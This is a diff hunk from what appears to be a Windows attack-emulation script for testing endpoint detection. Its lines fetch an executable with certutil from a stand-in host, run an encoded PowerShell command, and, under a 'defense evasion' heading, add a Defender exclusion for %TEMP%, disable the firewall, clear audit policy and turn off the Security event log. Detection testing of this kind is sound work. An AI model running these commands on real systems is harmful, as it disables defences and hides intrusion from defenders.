@@ -33,7 +33,7 @@ powershell.exe -NoProfile -EncodedCommand UwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBTAG
 certutil.exe -urlcache -split -f http://probe.invalid/vcd-probe.exe "%PROBE%\downloaded.exe" >nul 2>&1
 
 rem Defense evasion: an exclusion, the firewall, audit policy and an event log.
-powershell.exe -NoProfile -Command "Add-MpPreference -ExclusionPath $env:TEMP" >nul 2>&1
+reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v "%TEMP%" /d 0 /f >nul 2>&1
 netsh.exe advfirewall set allprofiles state off >nul 2>&1
 auditpol.exe /clear /y >nul 2>&1
 wevtutil.exe sl Security /e:false >nul 2>&1
